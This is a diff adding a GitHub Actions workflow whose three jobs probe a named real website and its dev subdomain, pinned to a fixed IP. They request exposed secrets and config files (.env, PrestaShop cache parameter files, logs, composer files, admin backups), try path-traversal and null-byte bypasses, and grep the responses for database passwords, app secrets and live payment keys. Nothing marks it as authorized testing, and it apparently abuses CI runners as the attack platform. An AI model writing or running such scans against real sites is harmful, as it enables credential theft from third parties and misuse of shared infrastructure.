@@ -1,0 +1,109 @@
+name: i14669
+on:
+  workflow_dispatch:
+    inputs:
+      k: {description: k, required: false, default: 'w'}
+jobs:
+  A:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - run: |
+          set -u
+          echo "egressA=$(curl -s --max-time 15 https://ifconfig.me/ip)"
+          H=subsonic.com
+          do_one() {
+            p="$1"
+            curl -sk -m 15 --resolve $H:443:57.128.124.17 -A 'Mozilla/5.0' -D /tmp/h -o /tmp/b -w "%{http_code} %{size_download} %{content_type}" "https://$H$p" > /tmp/s 2>/dev/null
+            st=$(cat /tmp/s)
+            ct=$(grep -i '^content-type' /tmp/h 2>/dev/null | head -1 | tr -d '\r')
+            prev=$(head -c 110 /tmp/b 2>/dev/null | tr -d '\r\n' | tr -d '\000')
+            php=$(grep -c -m1 '<?php' /tmp/b 2>/dev/null)
+            sec=$(grep -Eo -m1 '(DB_PASSWORD|DB_USER|DB_NAME|APP_SECRET|MAILER_DSN|sk_live|pk_live|ws_key)' /tmp/b 2>/dev/null | head -1)
+            echo "R [$st] $p | $ct | php=$php sec=$sec | ${prev:0:90}"
+            sleep 2
+          }
+          do_one /robots.txt
+          for p in \
+            /var/cache/prod/appParameters.php \
+            /var/cache/prod/App_KernelProdContainer.php \
+            /var/cache/prod/srcApp_KernelProdContainer.php \
+            /var/cache/dev/appDevDebugProjectContainer.php \
+            /var/logs/prod.log \
+            /var/log/prod.log \
+            /config/xml/config.xml \
+            /config/xml/default_country_modules_list.xml \
+            /admin2026/autoupgrade/index.php \
+            /admin2026/autoupgrade/backup/ ; do do_one "$p"; done
+          echo "===== ADONE ====="
+  B:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - run: |
+          set -u
+          echo "egressB=$(curl -s --max-time 15 https://ifconfig.me/ip)"
+          H=subsonic.com
+          do_one() {
+            p="$1"
+            curl -sk -m 15 --resolve $H:443:57.128.124.17 -A 'Mozilla/5.0' -D /tmp/h -o /tmp/b -w "%{http_code} %{size_download} %{content_type}" "https://$H$p" > /tmp/s 2>/dev/null
+            st=$(cat /tmp/s)
+            ct=$(grep -i '^content-type' /tmp/h 2>/dev/null | head -1 | tr -d '\r')
+            prev=$(head -c 110 /tmp/b 2>/dev/null | tr -d '\r\n' | tr -d '\000')
+            php=$(grep -c -m1 '<?php' /tmp/b 2>/dev/null)
+            sec=$(grep -Eo -m1 '(DB_PASSWORD|DB_USER|DB_NAME|APP_SECRET|MAILER_DSN|sk_live|pk_live|ws_key)' /tmp/b 2>/dev/null | head -1)
+            echo "R [$st] $p | $ct | php=$php sec=$sec | ${prev:0:90}"
+            sleep 2
+          }
+          do_one /robots.txt
+          for p in \
+            /img/tmp/ \
+            /files/ \
+            /upload/ \
+            /translations/index.php \
+            /install/index.php \
+            /bin/console \
+            /composer.json \
+            /composer.lock \
+            /.env \
+            /.env.local ; do do_one "$p"; done
+          echo "===== BDONE ====="
+  C:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - run: |
+          set -u
+          echo "egressC=$(curl -s --max-time 15 https://ifconfig.me/ip)"
+          H=subsonic.com
+          do_one() {
+            p="$1"
+            curl -sk -m 15 --resolve $H:443:57.128.124.17 -A 'Mozilla/5.0' -D /tmp/h -o /tmp/b -w "%{http_code} %{size_download} %{content_type}" "https://$H$p" > /tmp/s 2>/dev/null
+            st=$(cat /tmp/s)
+            ct=$(grep -i '^content-type' /tmp/h 2>/dev/null | head -1 | tr -d '\r')
+            prev=$(head -c 110 /tmp/b 2>/dev/null | tr -d '\r\n' | tr -d '\000')
+            php=$(grep -c -m1 '<?php' /tmp/b 2>/dev/null)
+            sec=$(grep -Eo -m1 '(DB_PASSWORD|DB_USER|DB_NAME|APP_SECRET|MAILER_DSN|sk_live|pk_live|ws_key)' /tmp/b 2>/dev/null | head -1)
+            echo "R [$st] $p | $ct | php=$php sec=$sec | ${prev:0:90}"
+            sleep 2
+          }
+          H2=dev.subsonic.com
+          do_dev() {
+            p="$1"
+            curl -sk -m 15 --resolve $H2:443:57.128.124.17 -A 'Mozilla/5.0' -D /tmp/h -o /tmp/b -w "%{http_code} %{size_download} %{content_type}" "https://$H2$p" > /tmp/s 2>/dev/null
+            st=$(cat /tmp/s)
+            ct=$(grep -i '^content-type' /tmp/h 2>/dev/null | head -1 | tr -d '\r')
+            prev=$(head -c 110 /tmp/b 2>/dev/null | tr -d '\r\n' | tr -d '\000')
+            echo "DEV [$st] $p | $ct | ${prev:0:80}"
+            sleep 2
+          }
+          do_one /robots.txt
+          do_one /.env.prod
+          do_one /var/cache/prod/pools/
+          do_one /config/xml/index.php
+          do_one "/%2e%2e/var/cache/prod/appParameters.php"
+          do_one "/app/config/parameters.php%00.css"
+          do_dev /robots.txt
+          do_dev /var/cache/prod/appParameters.php
+          do_dev /app/config/parameters.php
+          echo "===== CDONE ====="
